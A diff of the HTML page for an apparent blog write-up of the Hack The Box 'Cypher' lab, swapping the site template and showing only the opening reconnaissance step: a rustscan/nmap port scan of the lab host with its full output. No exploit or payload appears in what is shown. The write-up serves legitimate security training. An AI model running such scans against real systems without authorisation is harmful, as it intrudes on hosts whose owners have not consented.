@@ -1,515 +1,209 @@
-<!doctype html>
-<html lang="en">
-<head>
-  <meta charset="utf-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>root💀senseicat:~#</title>
-  <meta name="description" content="Hack. Eat. Sleep. Repeat. — CTF writeups, offensive-security field notes, and vulnerability research by SENSEIXENUS.">
-  <meta name="theme-color" content="#e8f2fb">
-  <script>
-    (function () {
-      try {
-        var pref = localStorage.getItem("sensei-theme-v2");
-        if (pref === "dark") document.documentElement.classList.add("dark");
-      } catch (e) {}
-    })();
-  </script>
-  <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Cpath fill='%23f25022' d='M2 5.5l9-1.3v7.3H2z'/%3E%3Cpath fill='%237fba00' d='M12.5 4l9.5-1.4v8.9h-9.5z'/%3E%3Cpath fill='%2300a4ef' d='M2 11.9h9v7.4l-9-1.3z'/%3E%3Cpath fill='%23ffb900' d='M12.5 11.9H22v8.9l-9.5-1.5z'/%3E%3C/svg%3E">
-  <link rel="preconnect" href="https://fonts.googleapis.com">
-  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500&family=IBM+Plex+Sans:wght@400;500;600;700&family=Zen+Kaku+Gothic+New:wght@400;500;700&display=swap" rel="stylesheet">
-  <link rel="stylesheet" href="/assets/css/w7.css?v=2026-12-21b">
-
-<meta name="generator" content="Hexo 8.1.2"></head>
-<body class="window-open win-max">
-
-  <!-- Shared icon sprite -->
-  <svg class="sprite" aria-hidden="true" focusable="false">
-    <defs>
-      <linearGradient id="lg-folder" x1="0" y1="0" x2="0" y2="1">
-        <stop offset="0" stop-color="#ffedb0"/><stop offset=".45" stop-color="#ffd257"/><stop offset="1" stop-color="#f0a21c"/>
-      </linearGradient>
-      <linearGradient id="lg-doc" x1="0" y1="0" x2="1" y2="1">
-        <stop offset="0" stop-color="#ffffff"/><stop offset="1" stop-color="#dceaf7"/>
-      </linearGradient>
-      <linearGradient id="lg-pdf" x1="0" y1="0" x2="0" y2="1">
-        <stop offset="0" stop-color="#f06a5e"/><stop offset="1" stop-color="#c0271b"/>
-      </linearGradient>
-      <linearGradient id="lg-bin" x1="0" y1="0" x2="1" y2="1">
-        <stop offset="0" stop-color="#eaf8ff" stop-opacity=".95"/><stop offset="1" stop-color="#9cc7e6" stop-opacity=".8"/>
-      </linearGradient>
-      <linearGradient id="lg-star" x1="0" y1="0" x2="0" y2="1">
-        <stop offset="0" stop-color="#ffe89a"/><stop offset="1" stop-color="#e8a900"/>
-      </linearGradient>
-      <linearGradient id="lg-metal" x1="0" y1="0" x2="0" y2="1">
-        <stop offset="0" stop-color="#f7fafc"/><stop offset=".38" stop-color="#c3d1dc"/><stop offset=".56" stop-color="#91a5b5"/><stop offset="1" stop-color="#61788a"/>
-      </linearGradient>
-    </defs>
-
-    <symbol id="i-win" viewBox="0 0 24 24">
-      <path fill="#f25022" d="M2 5.6l9-1.35v7.25H2z"/>
-      <path fill="#7fba00" d="M12.6 4.05L22 2.6v8.9h-9.4z"/>
-      <path fill="#00a4ef" d="M2 12.1h9v7.25l-9-1.35z"/>
-      <path fill="#ffb900" d="M12.6 12.1H22v8.9l-9.4-1.45z"/>
-    </symbol>
-
-    <symbol id="i-folder" viewBox="0 0 48 48">
-      <path d="M4 11h14.5l4 5H44a2.5 2.5 0 0 1 2.5 2.5V21H4z" fill="#dfa017"/>
-      <path d="M3 17.5h44.5a2 2 0 0 1 2 2v20a3 3 0 0 1-3 3H6a3 3 0 0 1-3-3z" fill="url(#lg-folder)" stroke="#c98b12" stroke-width=".8"/>
-      <path d="M3 18h46.5v5.5H3z" fill="#fff" opacity=".28"/>
-    </symbol>
-
-    <symbol id="i-doc" viewBox="0 0 48 48">
-      <path d="M10 3h20l10 10v31a3 3 0 0 1-3 3H10a3 3 0 0 1-3-3V6a3 3 0 0 1 3-3z" fill="url(#lg-doc)" stroke="#8fb4d4"/>
-      <path d="M30 3l10 10H33a3 3 0 0 1-3-3z" fill="#b9d6ec" stroke="#8fb4d4"/>
-      <g fill="#5b9fd8"><rect x="14" y="20" width="20" height="2.6" rx="1.3"/><rect x="14" y="26" width="20" height="2.6" rx="1.3"/><rect x="14" y="32" width="13" height="2.6" rx="1.3"/></g>
-    </symbol>
-
-    <symbol id="i-pdf" viewBox="0 0 48 48">
-      <path d="M10 3h20l10 10v31a3 3 0 0 1-3 3H10a3 3 0 0 1-3-3V6a3 3 0 0 1 3-3z" fill="#fff" stroke="#b9c8d5"/>
-      <path d="M30 3l10 10H33a3 3 0 0 1-3-3z" fill="#dbe7f1" stroke="#b9c8d5"/>
-      <rect x="11" y="22" width="26" height="13" rx="2" fill="url(#lg-pdf)"/>
-      <text x="24" y="32" text-anchor="middle" font-family="Segoe UI, Arial, sans-serif" font-size="9" font-weight="700" fill="#fff">PDF</text>
-    </symbol>
-
-    <symbol id="i-bin" viewBox="0 0 48 48">
-      <path d="M13 17h22l-2 25a3 3 0 0 1-3 2.6H18a3 3 0 0 1-3-2.6z" fill="url(#lg-bin)" stroke="#7caacb"/>
-      <path d="M18 20v19M24 20v19M30 20v19" stroke="#4f88b3" stroke-width="1.6" opacity=".7"/>
-      <path d="M10 12h28v5H10z" fill="#dff0fb" stroke="#7caacb"/>
-      <path d="M19 12l3-5h4l3 5" fill="none" stroke="#7caacb" stroke-width="2"/>
-      <path d="M12 15h24v2H12z" fill="#fff" opacity=".5"/>
-    </symbol>
-
-    <symbol id="i-star" viewBox="0 0 24 24">
-      <path d="M12 2.6l2.9 5.9 6.5.9-4.7 4.6 1.1 6.5-5.8-3.1-5.8 3.1 1.1-6.5L2.6 9.4l6.5-.9z" fill="url(#lg-star)" stroke="#c99700" stroke-width=".7"/>
-    </symbol>
-
-    <symbol id="i-globe" viewBox="0 0 24 24">
-      <circle cx="12" cy="12" r="9" fill="#cfe9ff" stroke="#2f7fc4" stroke-width="1.6"/>
-      <path d="M3.5 9.5h17M3.5 14.5h17M12 3c-2.6 2.4-4 5.6-4 9s1.4 6.6 4 9c2.6-2.4 4-5.6 4-9s-1.4-6.6-4-9z" fill="none" stroke="#2f7fc4" stroke-width="1.4"/>
-    </symbol>
-
-    <symbol id="i-shield" viewBox="0 0 24 24">
-      <path d="M12 2.2l8 3v6.2c0 5-3.3 8.9-8 10.4-4.7-1.5-8-5.4-8-10.4V5.2z" fill="#dcefff" stroke="#2f7fc4" stroke-width="1.5"/>
-      <path d="M8.2 12.2l2.6 2.6 5-5.2" fill="none" stroke="#1c6db3" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
-    </symbol>
-
-    <symbol id="i-term" viewBox="0 0 24 24">
-      <rect x="2" y="4" width="20" height="16" rx="2" fill="#16202b" stroke="#5d7b93"/>
-      <path d="M6 9l3.4 3L6 15" fill="none" stroke="#7fd27f" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"/>
-      <path d="M12 15.5h6" stroke="#dfeaf3" stroke-width="1.6" stroke-linecap="round"/>
-    </symbol>
-
-    <symbol id="i-github" viewBox="0 0 24 24">
-      <path fill="currentColor" d="M12 .3a12 12 0 0 0-3.8 23.4c.6.1.8-.3.8-.6v-2.2c-3.3.7-4-1.6-4-1.6-.6-1.4-1.4-1.8-1.4-1.8-1.1-.7.1-.7.1-.7 1.2.1 1.8 1.2 1.8 1.2 1.1 1.8 2.8 1.3 3.5 1 .1-.8.4-1.3.8-1.6-2.7-.3-5.5-1.3-5.5-5.9 0-1.3.5-2.4 1.2-3.2-.1-.3-.5-1.5.1-3.2 0 0 1-.3 3.3 1.2a11.5 11.5 0 0 1 6 0C17.3 4.6 18.3 5 18.3 5c.6 1.7.2 2.9.1 3.2.8.8 1.2 1.9 1.2 3.2 0 4.6-2.8 5.6-5.5 5.9.4.4.8 1.1.8 2.2v3.3c0 .3.2.7.8.6A12 12 0 0 0 12 .3z"/>
-    </symbol>
-
-    <symbol id="i-x" viewBox="0 0 24 24">
-      <path fill="currentColor" d="M18.9 1.2h3.7l-8.1 9.2 9.5 12.6h-7.4l-5.8-7.6-6.6 7.6H.5l8.6-9.8L0 1.2h7.6l5.2 6.9zm-1.3 19.6h2L6.5 3.3H4.3z"/>
-    </symbol>
-
-    <symbol id="i-net" viewBox="0 0 24 24">
-      <rect x="3" y="13" width="3.4" height="7" rx="1" fill="currentColor"/>
-      <rect x="8.7" y="9.5" width="3.4" height="10.5" rx="1" fill="currentColor"/>
-      <rect x="14.4" y="6" width="3.4" height="14" rx="1" fill="currentColor"/>
-      <rect x="20" y="2.5" width="3.4" height="17.5" rx="1" fill="currentColor" opacity=".35"/>
-    </symbol>
-
-    <symbol id="i-vol" viewBox="0 0 24 24">
-      <path d="M3 9.2h3.6L12 4.6v14.8L6.6 14.8H3z" fill="currentColor"/>
-      <path d="M15 8.6a5 5 0 0 1 0 6.8M17.8 6a8.7 8.7 0 0 1 0 12" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"/>
-    </symbol>
-
-    <symbol id="i-power" viewBox="0 0 24 24">
-      <path d="M12 3v8" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"/>
-      <path d="M6.4 6.2a8 8 0 1 0 11.2 0" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"/>
-    </symbol>
-
-    <symbol id="i-info" viewBox="0 0 48 48">
-      <circle cx="24" cy="24" r="20" fill="#dff0ff" stroke="#3c8fd1" stroke-width="2"/>
-      <circle cx="24" cy="15" r="3" fill="#1b5f9e"/>
-      <rect x="21" y="21" width="6" height="16" rx="3" fill="#1b5f9e"/>
-    </symbol>
-
-    <symbol id="i-chev" viewBox="0 0 16 16">
-      <path d="M6 3.5L10.5 8 6 12.5" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"/>
-    </symbol>
-
-
-    <symbol id="i-cat" viewBox="0 0 48 48">
-      <path d="M10.5 19.5L14 6.5l9 6h2l9-6 3.5 13c4.5 5 4.5 13-.5 18-4 4-9.5 6-13 6s-9-2-13-6c-5-5-5-13-.5-18z" fill="#26384a"/>
-      <path d="M17 27h3.2M27.8 27H31" stroke="#bfe7ff" stroke-width="2.4" stroke-linecap="round"/>
-      <path d="M22.4 33h3.2L24 35z" fill="#f0a24a"/>
-      <path d="M13 30l-5.5-1.5M13 34l-5.5 1M35 30l5.5-1.5M35 34l5.5 1" stroke="#8aa3b8" stroke-width="1.3" stroke-linecap="round"/>
-    </symbol>
-
-    <symbol id="i-headband" viewBox="0 0 48 48">
-      <path d="M15 31l-7 13 9.5-3.5 3.5 6.5 5.5-13z" fill="#294052" stroke="#1a2c3a"/>
-      <path d="M34 31l7 13-9.5-3.5-3.5 6.5-5.5-13z" fill="#203444" stroke="#1a2c3a"/>
-      <rect x="4" y="16" width="40" height="16" rx="4" fill="url(#lg-metal)" stroke="#4e6475" stroke-width="1.2"/>
-      <rect x="6" y="18" width="36" height="4.5" rx="2" fill="#fff" opacity=".38"/>
-      <path d="M24 36c-6.6 0-11.2-4.4-11.2-10.2S17.4 15.6 24 15.6s11.2 4.4 11.2 10.2S30.6 36 24 36zm0-3.2c4.6 0 8-3.1 8-7S28.6 18.8 24 18.8s-8 3.1-8 7 3.4 7 8 7z" fill="#334a5b" transform="translate(0 1.2)"/>
-      <path d="M24 33.6c-4.9 0-8.8-3.5-8.8-8s3.9-8 8.8-8 8.8 3.5 8.8 8-3.9 8-8.8 8zm0-3c3.5 0 6-2.2 6-5s-2.5-5-6-5-6 2.2-6 5 2.5 5 6 5z" fill="none"/>
-      <circle cx="24" cy="25.6" r="2.4" fill="#334a5b"/>
-    </symbol>
-
-    <symbol id="i-shuriken" viewBox="0 0 24 24">
-      <path d="M12 1.2l2.5 8.3 8.3 2.5-8.3 2.5L12 22.8l-2.5-8.3L1.2 12l8.3-2.5z" fill="currentColor"/>
-      <circle cx="12" cy="12" r="2.1" fill="#0b1a26"/>
-    </symbol>
-
-    <symbol id="i-moon" viewBox="0 0 24 24">
-      <path d="M20.4 14.8A8.8 8.8 0 0 1 9.2 3.6a9 9 0 1 0 11.2 11.2z" fill="currentColor"/>
-    </symbol>
-
-    <symbol id="i-sun" viewBox="0 0 24 24">
-      <circle cx="12" cy="12" r="4.1" fill="currentColor"/>
-      <g stroke="currentColor" stroke-width="1.7" stroke-linecap="round">
-        <path d="M12 2.2v2.3M12 19.5v2.3M2.2 12h2.3M19.5 12h2.3M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
-      </g>
-    </symbol>
-  </svg>
-
-  <div class="wallpaper" aria-hidden="true">
-    <span class="sun"></span>
-    <span class="glow g1"></span>
-    <span class="glow g2"></span>
-    <span class="glow g3"></span>
-    <span class="hill"></span>
-  </div>
-
-  <div class="desktop">
-    <div class="desktop-icons" aria-label="Desktop shortcuts">
-      <a class="dicon" href="/">
-        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg>
-        <span>My Blog</span>
-      </a>
-      <a class="dicon" href="/#notes">
-        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg>
-        <span>Notes</span>
-      </a>
-      <a class="dicon" href="/Andrew_Olumide_Ayejuyo-6.pdf" target="_blank" rel="noopener">
-        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-pdf"/></svg>
-        <span>Resume.pdf</span>
-      </a>
-      <button class="dicon" type="button" data-toast="Recycle Bin is empty. Your exploits are safe.">
-        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-bin"/></svg>
-        <span>Recycle Bin</span>
-      </button>
-    </div>
-
-    <div class="workspace">
-      <main class="window" id="win" data-state="open">
-        <header class="titlebar" id="titlebar" title="Double-click to maximize">
-          <span class="tb-icon"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg></span>
-          <span class="tb-title">File Explorer</span>
-          <span class="tb-sub">&mdash; cypher</span>
-          <div class="window-controls">
-            <button class="wc" type="button" id="btnMin" aria-label="Minimize"><span class="g-min"></span></button>
-            <button class="wc" type="button" id="btnMax" aria-label="Restore down"><span class="g-max"></span></button>
-            <button class="wc wc-close" type="button" id="btnClose" aria-label="Close"><span class="g-close"></span></button>
-          </div>
-        </header>
-
-        <div class="window-frame">
-
-          <div class="explorer">
-            <aside class="sidebar" aria-label="Blog navigation">
-              <h2 class="side-head"><svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg> Favorites </h2>
-              <a class="side-link" href="/">
-                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Home
-              </a>
-              <a class="side-link" href="/#notes">
-                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Notes
-              </a>
-              <a class="side-link" href="/#articles">
-                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Articles
-              </a>
-              <a class="side-link" href="/#tryhackme">
-                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> TryHackMe
-              </a>
-              <a class="side-link" href="/#hack-the-box">
-                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Hack The Box
-              </a>
-              <a class="side-link" href="/#proving-grounds">
-                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Proving Grounds
-              </a>
-              <a class="side-link" href="/#vulnhub">
-                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> VulnHub
-              </a>
-
-            </aside>
-
-            <section class="content" id="content">
-              
-              <a class="backhome" href="/"><span class="bh-arrow" aria-hidden="true">&larr;</span> Back to Home <span class="bh-jp" lang="ja">ホームへ戻る</span></a>
-              
-              
-              <div class="post-meta">
-                <span class="pm-cat">Hack The Box</span>
-                <a class="pm-all" href="/#hack-the-box">All Hack The Box writeups &rarr;</a>
-              </div>
-              
-              
-              
-              <hr>
-<h3 id="ctf-hackthebox">CTF: HACKTHEBOX</h3>
-<h3 id="lab-cypher">LAB-: CYPHER</h3>
+<!DOCTYPE html><html lang="en-us" theme-mode="dark"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>CTF: HACKTHEBOX | root💀senseicat:~#</title><meta name="keywords" content="Writeup,HTB,cypher"><meta name="description" content="CTF: HACKTHEBOX LAB-: CYPHER     Rustscan&#39;s output-:  1234567891011121314151617181920212223242526272829303132333435363738394041424344454647484950515253545556575859606162636465666768❯ rustscan -a cyph">
+<meta property="og:type" content="article">
+<meta property="og:title" content="CTF: HACKTHEBOX">
+<meta property="og:url" content="https://senseixenus.github.io/posts/ctf/HTB/cypher.html">
+<meta property="og:site_name" content="root💀senseicat:~#">
+<meta property="og:description" content="CTF: HACKTHEBOX LAB-: CYPHER     Rustscan&#39;s output-:  1234567891011121314151617181920212223242526272829303132333435363738394041424344454647484950515253545556575859606162636465666768❯ rustscan -a cyph">
+<meta property="og:locale" content="en_US">
+<meta property="og:image" content="https://github.com/user-attachments/assets/98f18401-bf3e-4d72-af9a-48ef1777eaa8">
+<meta property="og:image" content="https://github.com/user-attachments/assets/ceee1d75-8398-4293-b3e3-925b6e6cdc41">
+<meta property="og:image" content="https://github.com/user-attachments/assets/87250fcc-9f25-45fe-84bd-e3e5deb27aff">
+<meta property="og:image" content="https://github.com/user-attachments/assets/d0fb74a9-3e97-4bc1-8447-46e2a3fadc6d">
+<meta property="og:image" content="https://github.com/user-attachments/assets/bb3610b1-c224-4c9b-9544-c050803b49ba">
+<meta property="og:image" content="https://github.com/user-attachments/assets/ccc8a69c-14f6-4d86-88d2-7df6555bed74">
+<meta property="og:image" content="https://github.com/user-attachments/assets/1be00b57-3d91-43b0-aeaf-c609d019ce64">
+<meta property="og:image" content="https://github.com/user-attachments/assets/2e51741c-e513-43cb-9be9-e38d25b9b6fa">
+<meta property="og:image" content="https://github.com/user-attachments/assets/8c81c787-16db-4a85-b982-59dd93e208b5">
+<meta property="og:image" content="https://github.com/user-attachments/assets/004270a0-10a8-4c15-bb8d-b4a6bdfa5c88">
+<meta property="og:image" content="https://github.com/user-attachments/assets/f4c10ba2-47ec-4ccd-8210-a76b16922c10">
+<meta property="og:image" content="https://github.com/user-attachments/assets/92e40bcf-c2f9-4785-bc9b-f4fa06b92bf9">
+<meta property="og:image" content="https://github.com/user-attachments/assets/97017b8d-dcbb-40ce-8bd5-8c4504aea3fc">
+<meta property="og:image" content="https://github.com/user-attachments/assets/edd48d49-d108-49af-971e-051bfe498a2d">
+<meta property="og:image" content="https://github.com/user-attachments/assets/2f2fd218-119f-4a79-830b-6cdb657fc0fb">
+<meta property="og:image" content="https://github.com/user-attachments/assets/020a7fd5-e6cf-4608-ab35-6fee5a1775bc">
+<meta property="article:published_time" content="2025-03-28T11:23:57.000Z">
+<meta property="article:modified_time" content="2025-03-28T11:23:57.000Z">
+<meta property="article:author" content="SENSEIXENUS">
+<meta property="article:tag" content="HTB">
+<meta property="article:tag" content="Writeup">
+<meta property="article:tag" content="cypher">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://github.com/user-attachments/assets/98f18401-bf3e-4d72-af9a-48ef1777eaa8"><link rel="canonical" href="https://senseixenus.github.io/posts/ctf/HTB/cypher"><link rel="icon" type="image/x-icon" href="/favicon.ico"><link rel="preload" as="font" crossorigin="anonymous" href="/font/Bender.ttf"><link rel="preload" as="font" crossorigin="anonymous" href="/font/BenderLight.woff2"><link rel="preload" as="font" crossorigin="anonymous" href="/font/JetBrainsMono-Regular.woff2"><link rel="stylesheet" href="/css/arknights.css"><style>@font-face {
+  font-family: Bender;
+  src: local('Bender'), url("/font/Bender.ttf"), url("/font/Bender.otf");
+}
+@font-face {
+  font-family: BenderLight;
+  src: local('BenderLight'), url("/font/BenderLight.woff2") format('woff2');
+}
+@font-face {
+  font-family: 'JetBrains Mono';
+  src: local('JetBrains Mono'), url('/font/JetBrainsMono-Regular.woff2') format('woff2');
+}
+</style><meta name="page-config" content="{&quot;code_fold&quot;:null}"><script class="pjax-js">var config = {"root":"/","code_fold":20,"search":{"preload":false,"activeHolder":"Enter here","blurHolder":"Search","noResult":"Data \"$0\" not found"},"code":{"codeInfo":"$0 - $1 lines","copy":"copy"}};
+var page_config = {
+  code_fold: null
+};
+function updatePageConfig() {
+  var newPageConfig = document.querySelector('meta[name="page-config"]');
+  if (newPageConfig) {
+    page_config = JSON.parse(newPageConfig.content);
+  }
+}
+document.addEventListener('pjax:complete', function() { updatePageConfig(); });
+updatePageConfig();</script><link type="text/css" rel="stylesheet" href="/lib/encrypt/hbe.style.css"><link type="text/css" rel="stylesheet" href="//unpkg.com/lightgallery@2.7.1/css/lightgallery.css"><link type="text/css" rel="stylesheet" href="//unpkg.com/lightgallery@2.7.1/css/lg-zoom.css"><link type="text/css" rel="stylesheet" href="//unpkg.com/lightgallery@2.7.1/css/lg-thumbnail.css"><link type="text/css" rel="stylesheet" href="/lib/fontawesome/css/all.min.css"><script>if (window.localStorage.getItem('theme-mode') === 'light')
+ document.documentElement.setAttribute('theme-mode', 'light')
+if (window.localStorage.getItem('theme-mode') === 'dark')
+ document.documentElement.setAttribute('theme-mode', 'dark')</script><style>@font-face {
+ font-family: BenderLight;
+ src: local('Bender'), url("/font/BenderLight.woff2") format('woff2');
+}
+@font-face {
+ font-family: 'JetBrains Mono';
+ src: local('JetBrains Mono'), url('/font/JetBrainsMono-Regular.woff2') format('woff2');
+}</style><style>:root {
+ --dark-background: url('/img/bk.jpg');
+ --light-background: url('/img/pc-bg.jpg');
+ --theme-encrypt-confirm: 'confirm'
+}</style><script defer src="/js/arknights.js"></script><script defer src="/js/search.js"></script><script async src="//unpkg.com/lightgallery@2.7.1/lightgallery.min.js"></script><script async src="//unpkg.com/lightgallery@2.7.1/plugins/zoom/lg-zoom.min.js"></script><script async src="//unpkg.com/lightgallery@2.7.1/plugins/thumbnail/lg-thumbnail.min.js"></script><script async src="/lib/encrypt/hbe.js"></script><script async src="/js/pjax.js"></script><script class="pjax-js">reset= () => {document.querySelector('.lg-container')?.remove()
+lightGallery(document.getElementById('post-bg'), {
+  plugins: [lgZoom,lgThumbnail],
+  selector: '.item-img'})}</script><script>window.addEventListener("load",() => {pjax = new Pjax({
+ cacheBust: false,
+ selectors: ['title','article','#aside-block','.pjax-js','data-pjax','.vercount','meta[name=page-config]'],
+ switches: {'article': Pjax.switches.sideBySide},
+ switchesOptions: {
+   'article': {
+     classNames: {
+       remove: "pjax-out",
+       add: "pjax-in"
+     }
+   }
+ }
+});
+document.addEventListener("pjax:complete", reset);reset()})</script><script class="pjax-js">reset= () => {document.querySelector('.lg-container')?.remove()
+const postBg = document.querySelector('#post-bg');
+if (postBg) lightGallery(postBg, {
+  plugins: [lgZoom,lgThumbnail],
+  selector: '.item-img'})}</script><script>window.addEventListener("load",() => {pjax = new Pjax({
+ cacheBust: false,
+ selectors: ['title','article','#aside-block','.pjax-js','data-pjax','.vercount','meta[name=page-config]'],
+ switches: {'article': Pjax.switches.sideBySide},
+ switchesOptions: {
+   'article': {
+     classNames: {
+       remove: "pjax-out",
+       add: "pjax-in"
+     }
+   }
+ }
+});
+document.addEventListener("pjax:complete", reset);reset()})</script><meta name="generator" content="Hexo 8.1.2"><link rel="alternate" href="/atom.xml" title="root💀senseicat:~#" type="application/atom+xml">
+</head><body><div class="loading" style="opacity: 0;"><div class="loadingBar left"></div><div class="loadingBar right"></div></div><main><header class="closed"><div class="navBtn"><i class="navBtnIcon"><span class="navBtnIconBar"></span><span class="navBtnIconBar"></span><span class="navBtnIconBar"></span></i></div><nav><div class="navItem" id="search-header"><span class="navItemTitle"><input autocomplete="off" autocorrect="off" autocapitalize="none" placeholder="Search" spellcheck="false" maxlength="50" type="text" id="search-input"></span></div><div class="navItem" id="search-holder"></div><div class="search-popup" tabindex="0"><div id="search-result"></div></div><ol class="navContent"><li class="navItem"><a class="navBlock" href="/"><span class="navItemTitle">Home</span></a></li><li class="navItem" matchdata="categories,tags"><a class="navBlock" href="/archives/"><span class="navItemTitle">Archives</span></a></li><li class="navItem"><a class="navBlock" href="/posts/Notes/Notes.html"><span class="navItemTitle">Notes</span></a></li><li class="navItem"><a class="navBlock" href="/posts/ctf/"><span class="navItemTitle">CTF Writeups</span></a></li><li class="navItem"><a class="navBlock" href="/tags/"><span class="navItemTitle">Tags</span></a></li><li class="navItem"><a class="navBlock" href="/about/"><span class="navItemTitle">About</span></a></li></ol></nav></header><article><div id="post-bg"><div id="post-title"><h1>CTF: HACKTHEBOX</h1><div id="post-info"><span>First Post: <div class="control"><time datetime="2025-03-28T11:23:57.000Z" id="date"> 2025-03-28</time></div></span></div></div><hr><div id="post-content"><hr>
+<h3 id="ctf-hackthebox"><a href="#ctf-hackthebox" class="headerlink" title="ctf-hackthebox"></a>CTF: HACKTHEBOX</h3>
+<h3 id="lab-cypher"><a href="#lab-cypher" class="headerlink" title="lab-cypher"></a>LAB-: CYPHER</h3>
 <hr>
-<p><img src="https://github.com/user-attachments/assets/98f18401-bf3e-4d72-af9a-48ef1777eaa8" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/98f18401-bf3e-4d72-af9a-48ef1777eaa8'><img src="https://github.com/user-attachments/assets/98f18401-bf3e-4d72-af9a-48ef1777eaa8" alt="image"></p>
 <hr>
 <ul>
 <li>Rustscan's output-:</li>
 </ul>
-<pre><code class="language-bash">❯ rustscan -a cypher.htb -- -Pn -sC -sV
-.----. .-. .-. .----..---.  .----. .---.   .--.  .-. .-.
-| &#123;&#125;  &#125;| &#123; &#125; |&#123; &#123;__ &#123;_   _&#125;&#123; &#123;__  /  ___&#125; / &#123;&#125; \ |  `| |
-| .-. \| &#123;_&#125; |.-._&#125; &#125; | |  .-._&#125; &#125;\     &#125;/  /\  \| |\  |
-`-' `-'`-----'`----'  `-'  `----'  `---' `-'  `-'`-' `-'
-The Modern Day Port Scanner.
-________________________________________
-: https://discord.gg/GFrQsGy           :
-: https://github.com/RustScan/RustScan :
- --------------------------------------
-Nmap? More like slowmap.🐢
-
-[~] The config file is expected to be at &quot;/home/sensei/.rustscan.toml&quot;
-[!] File limit is lower than default batch size. Consider upping with --ulimit. May cause harm to sensitive servers
-[!] Your file limit is very small, which negatively impacts RustScan's speed. Use the Docker image, or up the Ulimit with '--ulimit 5000'. 
-Open 10.10.11.57:22
-Open 10.10.11.57:80
-[~] Starting Script(s)
-[&gt;] Script to be run Some(&quot;nmap -vvv -p &#123;&#123;port&#125;&#125; &#123;&#123;ip&#125;&#125;&quot;)
-
-Host discovery disabled (-Pn). All addresses will be marked 'up' and scan times may be slower.
-[~] Starting Nmap 7.94SVN ( https://nmap.org ) at 2025-03-27 08:43 WAT
-NSE: Loaded 156 scripts for scanning.
-NSE: Script Pre-scanning.
-NSE: Starting runlevel 1 (of 3) scan.
-Initiating NSE at 08:43
-Completed NSE at 08:43, 0.00s elapsed
-NSE: Starting runlevel 2 (of 3) scan.
-Initiating NSE at 08:43
-Completed NSE at 08:43, 0.00s elapsed
-NSE: Starting runlevel 3 (of 3) scan.
-Initiating NSE at 08:43
-Completed NSE at 08:43, 0.00s elapsed
-Initiating Connect Scan at 08:43
-Scanning cypher.htb (10.10.11.57) [2 ports]
-Discovered open port 22/tcp on 10.10.11.57
-Discovered open port 80/tcp on 10.10.11.57
-Completed Connect Scan at 08:43, 0.20s elapsed (2 total ports)
-Initiating Service scan at 08:44
-Scanning 2 services on cypher.htb (10.10.11.57)
-Completed Service scan at 08:44, 14.69s elapsed (2 services on 1 host)
-NSE: Script scanning 10.10.11.57.
-NSE: Starting runlevel 1 (of 3) scan.
-Initiating NSE at 08:44
-Completed NSE at 08:44, 7.12s elapsed
-NSE: Starting runlevel 2 (of 3) scan.
-Initiating NSE at 08:44
-Completed NSE at 08:44, 1.07s elapsed
-NSE: Starting runlevel 3 (of 3) scan.
-Initiating NSE at 08:44
-Completed NSE at 08:44, 0.00s elapsed
-Nmap scan report for cypher.htb (10.10.11.57)
-Host is up, received user-set (0.20s latency).
-Scanned at 2025-03-27 08:43:58 WAT for 25s
-
-PORT   STATE SERVICE REASON  VERSION
-22/tcp open  ssh     syn-ack OpenSSH 9.6p1 Ubuntu 3ubuntu13.8 (Ubuntu Linux; protocol 2.0)
-| ssh-hostkey: 
-|   256 be:68:db:82:8e:63:32:45:54:46:b7:08:7b:3b:52:b0 (ECDSA)
-| ecdsa-sha2-nistp256 AAAAE2VjZHNhLXNoYTItbmlzdHAyNTYAAAAIbmlzdHAyNTYAAABBBMurODrr5ER4wj9mB2tWhXcLIcrm4Bo1lIEufLYIEBVY4h4ZROFj2+WFnXlGNqLG6ZB+DWQHRgG/6wg71wcElxA=
-|   256 e5:5b:34:f5:54:43:93:f8:7e:b6:69:4c:ac:d6:3d:23 (ED25519)
-|_ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIEqadcsjXAxI3uSmNBA8HUMR3L4lTaePj3o6vhgPuPTi
-80/tcp open  http    syn-ack nginx 1.24.0 (Ubuntu)
-|_http-title: GRAPH ASM
-| http-methods: 
-|_  Supported Methods: GET HEAD
-|_http-server-header: nginx/1.24.0 (Ubuntu)
-Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
-</code></pre>
